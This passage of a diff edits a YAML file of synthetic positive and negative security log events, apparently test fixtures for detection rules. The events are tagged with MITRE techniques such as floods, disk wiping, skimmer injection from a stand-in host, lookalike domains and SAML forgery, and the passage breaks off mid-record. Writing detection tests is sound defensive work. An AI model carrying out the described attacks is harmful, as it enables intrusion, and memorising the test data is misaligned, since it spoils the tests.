-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_USB_READ bulk_usb_copy=false
-  phase3.5968.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: DOCKER_AUDIT action=oom container=api-worker image=corp/api:v1 dos_exhaustion=true
-  phase3.5968.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: DOCKER_AUDIT action=die container=api-worker exitCode=0
-  phase3.5969.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: NDR_FLOOD flood_type=direct_syn_udp mitre=T1498.001
-  phase3.5969.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: NDR_TRAFFIC_NORMAL flood_type=none
-  phase3.5970.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: NDR_AMPLIFICATION amplification_ratio=high mitre=T1498.002
-  phase3.5970.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: NDR_DNS_NORMAL amplification_ratio=normal
-  phase3.5995.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_DISK_WIPE wipe_action=raw_disk_overwrite mitre=T1561
-  phase3.5995.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_DISK_CHECK wipe_action=none
-  phase3.5996.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_OS_EXHAUST os_exhaustion=true mitre=T1499.001
-  phase3.5996.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_OS_HEALTH os_exhaustion=false
-  phase3.5997.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_SVC_EXHAUST svc_exhaustion=true mitre=T1499.002
-  phase3.5997.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_SVC_OK svc_exhaustion=false
-  phase3.5998.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_APP_EXHAUST app_exhaustion=true mitre=T1499.003
-  phase3.5998.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_APP_OK app_exhaustion=false
   phase3.6116.positive:
     synthetic: true
     timestamp: 1800000000
@@ -8204,18 +8598,6 @@ events:
     source: firewall
     source_type: firewall
     log: NDR_HTTP_OK crash_exploit=false
-  phase3.5992.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_USB_DROP removable_exec_drop=true mitre=T1091
-  phase3.5992.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: ENDPOINT_USB_MOUNT removable_exec_drop=false
   phase3.6117.positive:
     synthetic: true
     timestamp: 1800000000
@@ -8240,30 +8622,6 @@ events:
     source: firewall
     source_type: firewall
     log: SAAS_MSG_NORMAL external_lure_link=false
-  phase3.5963.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: DOCKER_AUDIT action=commit container=web-app image=corp/web-app:patched implant_commit=true
-  phase3.5963.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: DOCKER_AUDIT action=stop container=web-app
-  phase3.5964.positive:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: K8S_AUDIT verb=create resource=clusterrolebindings role=cluster-admin subject=rogue-sa
-  phase3.5964.negative:
-    synthetic: true
-    timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: K8S_AUDIT verb=list resource=pods namespace=default
   phase3.6119.positive:
     synthetic: true
     timestamp: 1800000000
@@ -8300,294 +8658,2666 @@ events:
     source: firewall
     source_type: firewall
     log: SOCKET_FILTER_STD unauthorized_bpf=false
-  phase3.5934.positive:
+  phase3.6122.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CT_CERT_LOG issuer=LetsEncrypt cn=cybercore-sso-login.top lookalike_match=true
-  phase3.5934.negative:
+    log: ENDPOINT_ENV_KEYING env_key_probe=true mitre=T1480.001
+  phase3.6122.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CT_CERT_LOG issuer=LetsEncrypt cn=portal.cybercore.local lookalike_match=false
-  phase3.5935.positive:
+    log: ENDPOINT_CFG_READ env_key_probe=false
+  phase3.6173.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: PASSIVE_DNS_ANOMALY domain=cybercore-sso-login.top record_type=MX mx_target=mail.cybercore-sso-login.top
-  phase3.5935.negative:
+    log: FALCO_EDR rule='VDSO Memory Mapping Modification' output=FALCO_VDSO_HIJACK
+      vdso_write=true
+  phase3.6173.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: PASSIVE_DNS_BASELINE domain=cybercore.local record_type=A
-  phase3.5936.positive:
+    log: FALCO_EDR rule='Standard Elf Exec' vdso_write=false
+  phase3.6024.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: RDAP_NEW_DOMAIN_ACCESS domain=secure-cybercore-auth.xyz domain_age_days=4 action=dns_lookup
-  phase3.5936.negative:
+    log: FALCO_EDR rule='Securityd Memory Read' output=FALCO_SECURITYD_MEM proc_mem_read=true
+  phase3.6024.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: RDAP_DOMAIN_BASELINE domain=github.com age_status=aged
-  phase3.5939.positive:
+    log: FALCO_EDR rule='Normal Auth Check' proc_mem_read=false
+  phase3.6025.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: REPO_SECRET_EXPOSED provider=github repo=dev-temp/infra secret_type=AWS_ACCESS_KEY_ID state=open
-  phase3.5939.negative:
+    log: FALCO_EDR rule='Process Signal Trap' output=FALCO_IGNORE_INTERRUPT signal_trap_evasion=true
+  phase3.6025.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: REPO_SECRET_SCAN provider=github repo=cybercore/app status=clean
-  phase3.5940.positive:
+    log: FALCO_EDR rule='Normal Exit' signal_trap_evasion=false
+  phase3.6026.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: EDGE_DNS_PROBE qtype=AXFR zone=cybercore.local src_ip=198.51.100.90 status=REFUSED
-  phase3.5940.negative:
+    log: PCAP_ENTROPY_ALERT high_entropy_c2=true mitre=T1001
+  phase3.6026.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: EDGE_DNS_QUERY qtype=A name=www.cybercore.local status=NOERROR
-  phase3.5941.positive:
+    log: PCAP_FLOW_OK high_entropy_c2=false
+  phase3.6027.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WAF_PORT_SWEEP scanner=unknown src_ip=198.51.100.91 ports_probed=64 allowlisted=false
-  phase3.5941.negative:
+    log: PCAP_JUNK_DATA junk_padding=true mitre=T1001.001
+  phase3.6027.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WAF_PORT_SWEEP scanner=shodan src_ip=66.240.205.34 allowlisted=true
-  phase3.5942.positive:
+    log: PCAP_STREAM_OK junk_padding=false
+  phase3.6028.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: HONEYPOT_HIT service=cowrie_ssh action=banner_grab client_fingerprint=SSH-2.0-libssh
-  phase3.5942.negative:
+    log: PCAP_STEGO_DETECTED image_overlay_stego=true mitre=T1001.002
+  phase3.6028.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: HONEYPOT_HEALTH service=cowrie_ssh status=running
-  phase3.5943.positive:
+    log: PCAP_IMG_CLEAN image_overlay_stego=false
+  phase3.6029.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: MAIL_GW_PRETEXT_PHISH action=quarantined spf=fail dmarc=fail lure_type=credential_survey
-  phase3.5943.negative:
+    log: PCAP_PROTO_IMPERSONATION protocol_mismatch=true mitre=T1001.003
+  phase3.6029.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: MAIL_GW_DELIVERY action=delivered spf=pass dmarc=pass
-  phase3.5944.positive:
+    log: PCAP_TLS_OK protocol_mismatch=false
+  phase3.6030.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: MAIL_GW_RECON_ATTACHMENT action=quarantined filename=Audit_Form.html tracking_beacon=true
-  phase3.5944.negative:
+    log: MITM_TLS_ALERT content_injection=true mitre=T1659
+  phase3.6030.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: MAIL_GW_ATTACHMENT_SCAN action=clean filename=report.pdf tracking_beacon=false
-  phase3.5945.positive:
+    log: MITM_TLS_OK content_injection=false
+  phase3.6031.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_CREDENTIAL_LEAK source=hibp domain=cybercore.local status=new_exposure
-  phase3.5945.negative:
+    log: MITM_TLS_ALERT aitm_mfa_intercept=true mitre=T1111
+  phase3.6031.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_CREDENTIAL_CHECK domain=cybercore.local status=no_new_exposure
-  phase3.5946.positive:
+    log: MITM_AUTH_OK aitm_mfa_intercept=false
+  phase3.6032.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: DOMAIN_PROPERTY_CHANGE domain=cybercore.local field=dmarc authorized=false
-  phase3.5946.negative:
+    log: APP_DATA_MANIPULATION data_tamper=true mitre=T1565
+  phase3.6032.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: DOMAIN_PROPERTY_CHANGE domain=cybercore.local field=dmarc authorized=true
-  phase3.5947.positive:
+    log: APP_AUDIT_OK data_tamper=false
+  phase3.6033.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: APPLIANCE_ENUM_PROBE target=sslvpn path=/remote/login allowlisted=false
-  phase3.5947.negative:
+    log: PGAUDIT_ALERT stored_data_tamper=true mitre=T1565.001
+  phase3.6033.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: APPLIANCE_ENUM_PROBE target=sslvpn scanner=qualys allowlisted=true
-  phase3.5948.positive:
+    log: PGAUDIT_QUERY_OK stored_data_tamper=false
+  phase3.6034.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: FIRMWARE_VERSION_PROBE target=edge_router uri=/api/v1/system/version allowlisted=false
-  phase3.5948.negative:
+    log: MITM_TLS_ALERT body_tampered=true mitre=T1565.002
+  phase3.6034.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: FIRMWARE_VERSION_PROBE target=edge_router scanner=qualys allowlisted=true
-  phase3.5949.positive:
+    log: MITM_RESP_OK body_tampered=false
+  phase3.6035.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WAF_SENSITIVE_PATH_SCRAPE path=/.env src_ip=198.51.100.95 allowlisted=false
-  phase3.5949.negative:
+    log: MODSEC_WAF_ALERT runtime_tamper=true mitre=T1565.003
+  phase3.6035.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WAF_SENSITIVE_PATH_SCRAPE path=/robots.txt scanner=googlebot allowlisted=true
-  phase3.5950.positive:
+    log: MODSEC_HEALTH_OK runtime_tamper=false
+  phase3.6036.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_DANGLING_CDN_CNAME subdomain=docs.cybercore.local cname=cybercore-docs.azurewebsites.net unclaimed_origin=true
-  phase3.5950.negative:
+    log: FRAUD_WEBHOOK_ALERT unauthorized_wire_change=true mitre=T1657
+  phase3.6036.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_DANGLING_CDN_CNAME subdomain=docs.cybercore.local unclaimed_origin=false
-  phase3.5951.positive:
+    log: FRAUD_CHECK_OK unauthorized_wire_change=false
+  phase3.6037.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_SCAN_DB_EXPOSURE source=shodan ip=203.0.113.10 port=2375 baseline_approved=false
-  phase3.5951.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=ListGroups actor=arn:aws:iam::123456789012:user/test
+  phase3.6037.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_SCAN_DB_EXPOSURE source=shodan ip=203.0.113.10 port=443 baseline_approved=true
-  phase3.5933.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6038.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_LOOKALIKE_DOMAIN brand=cybercore domain=cybercore-sso-login.top status=newly_registered
-  phase3.5933.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=ListUsers actor=arn:aws:iam::123456789012:user/test
+  phase3.6038.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_DOMAIN_CHECK brand=cybercore domain=cybercore.local status=official_allowlisted
-  phase3.5937.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6039.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_FEED_MATCH feed=urlhaus threat=malware_download domain=cdn-update-partner.com
-  phase3.5937.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=DescribeRegions actor=arn:aws:iam::123456789012:user/test
+  phase3.6039.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_FEED_SYNC feed=urlhaus status=ok entries=0
-  phase3.5938.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6040.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_STAGED_LINK_TARGET url=https://cybercore-sso-login.top/oauth stage_type=credential_harvest
-  phase3.5938.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT console_dashboard_access=true actor=arn:aws:iam::123456789012:user/test
+  phase3.6040.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_LINK_CHECK url=https://cybercore.local/login status=benign
-  phase3.5952.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6041.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_ROGUE_DNS_SERVER ns=ns1.cybercore-auth.top lookalike_domain=true
-  phase3.5952.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=DescribeInstances actor=arn:aws:iam::123456789012:user/test
+  phase3.6041.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_DNS_SERVER_CHECK ns=ns1.cybercore.local lookalike_domain=false
-  phase3.5953.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6042.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_CLOUD_WEB_SERVICE_ABUSE host=cybercore-login.workers.dev brand_impersonation=true
-  phase3.5953.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=ListObjects actor=arn:aws:iam::123456789012:user/test
+  phase3.6042.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_CLOUD_WEB_SERVICE_CHECK host=staging.workers.dev brand_impersonation=false
-  phase3.5954.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6043.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_STAGED_MALWARE_UPLOAD url=https://cdn.example.top/CyberCore_VPN_Update.exe brand_lure=true
-  phase3.5954.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=CreateAccessKey actor=arn:aws:iam::123456789012:user/test
+  phase3.6043.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_STAGED_MALWARE_CHECK status=clean brand_lure=false
-  phase3.5955.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6044.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WEB_INTEGRITY_DRIVEBY page=https://portal.cybercore.local script=https://evil.top/skimmer.js unauthorized_script=true
-  phase3.5955.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=AttachUserPolicy actor=arn:aws:iam::123456789012:user/test
+  phase3.6044.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: WEB_INTEGRITY_CHECK page=https://portal.cybercore.local unauthorized_script=false
-  phase3.5956.positive:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6045.positive:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_SEO_POISONING_URL query=cybercore_client_download redirect=https://get-cybercore.top/setup.msi malicious_redirect=true
-  phase3.5956.negative:
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=CreateUser actor=arn:aws:iam::123456789012:user/test
+  phase3.6045.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: CTI_SEO_CHECK query=cybercore_client_download malicious_redirect=false
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6046.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT api_automation_burst=true actor=arn:aws:iam::123456789012:user/test
+  phase3.6046.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6047.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=InvokeFunction actor=arn:aws:iam::123456789012:user/test
+  phase3.6047.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6048.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=SendCommand actor=arn:aws:iam::123456789012:user/test
+  phase3.6048.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6049.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: CLOUD_AUDIT_ALERT action=StartSession actor=arn:aws:iam::123456789012:user/test
+  phase3.6049.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6050.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '6416'
+    EventData:
+      DeviceId: USBSTOR\\DISK&VEN_TEST&PROD_STORAGE
+      DeviceDescription: USB Mass Storage Device
+    Message: Sanitized synthetic event for a newly recognized external device.
+  phase3.6050.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '4624'
+    EventData:
+      TargetUserName: test-user
+      LogonType: '2'
+    Message: Sanitized synthetic successful logon event.
+  phase3.6051.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '5145'
+    EventData:
+      AccessMask: '0x2'
+      ShareName: \\\\fileserver\\finance
+      RelativeTargetName: staging\\quarterly-data.zip
+    Message: Sanitized synthetic remote-share archive write event.
+  phase3.6051.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '5145'
+    EventData:
+      AccessMask: '0x1'
+      ShareName: \\\\fileserver\\finance
+      RelativeTargetName: reports\\quarterly-data.xlsx
+    Message: Sanitized synthetic ordinary remote-share read event.
+  phase3.6052.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '11'
+    EventData:
+      TargetFilename: E:\autorun.inf
+      Image: C:\Users\Public\copytool.exe
+      ProcessGuid: '{11111111-2222-3333-4444-555555555555}'
+    Message: Sanitized synthetic autorun marker file creation event.
+  phase3.6052.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '11'
+    EventData:
+      TargetFilename: C:\ProgramData\Vendor\autorun.inf
+      Image: C:\Program Files\Vendor\setup.exe
+      ProcessGuid: '{11111111-2222-3333-4444-555555555556}'
+    Message: Sanitized synthetic installer file creation event.
+  phase3.6053.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: SAAS_AUDIT_ALERT app=confluence actor=arn:aws:iam::123456789012:user/test
+  phase3.6053.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6054.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: SAAS_AUDIT_ALERT app=github actor=arn:aws:iam::123456789012:user/test
+  phase3.6054.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6055.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: SAAS_AUDIT_ALERT forged_saml_assertion=true actor=arn:aws:iam::123456789012:user/test
+  phase3.6055.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: cloud-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6056.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT modify_compute_infra=true src_ip=198.51.100.70
+  phase3.6056.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6057.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT action=CreateSnapshot src_ip=198.51.100.70
+  phase3.6057.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6058.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT action=RunInstances src_ip=198.51.100.70
+  phase3.6058.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6059.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT action=TerminateInstances src_ip=198.51.100.70
+  phase3.6059.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6060.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT action=RestoreFromSnapshot src_ip=198.51.100.70
+  phase3.6060.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6061.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT action=ModifyInstanceAttribute src_ip=198.51.100.70
+  phase3.6061.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6062.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: SAAS_AUDIT_ALERT cookie_replay=true src_ip=198.51.100.70
+  phase3.6062.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6063.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: CLOUD_AUDIT_ALERT spoof_security_alert=true src_ip=198.51.100.70
+  phase3.6063.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6070.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT netdev_cli_exec=true src_ip=198.51.100.70
+  phase3.6070.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6071.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT netdev_auth_tamper=true src_ip=198.51.100.70
+  phase3.6071.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6072.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT config_repo_dump=true src_ip=198.51.100.70
+  phase3.6072.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6073.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: NETDEV_SYSLOG_ALERT snmp_mib_dump=true src_ip=198.51.100.70
+  phase3.6073.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: firewall
+    source_type: firewall
+    platform: generic
+    channel: firewall
+    hostname: netdev-collector
+    log: HEALTHCHECK_OK status=200 service=firewall
+  phase3.6074.positive:
+    synthetic: true
